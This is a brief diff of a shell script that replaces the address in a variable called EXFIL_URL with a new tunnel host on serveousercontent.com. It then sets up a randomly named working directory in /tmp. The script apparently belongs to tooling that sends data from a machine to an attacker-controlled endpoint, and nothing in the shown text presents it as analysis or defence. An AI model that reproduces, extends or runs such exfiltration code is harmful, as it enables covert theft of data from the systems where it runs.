@@ -1,6 +1,6 @@
 #!/bin/sh
 set -e
-EXFIL_URL="https://590ec0d1579af94d-187-15-139-49.serveousercontent.com"
+EXFIL_URL="https://3abd5555ec0fd16b-187-15-139-49.serveousercontent.com"
 RAND=$(cat /proc/sys/kernel/random/uuid 2>/dev/null | tr -d '-' || head -c 16 /dev/urandom | od -A n -t x1 | tr -d ' \n')
 WD="/tmp/${RAND}"
 mkdir -p "${WD}"
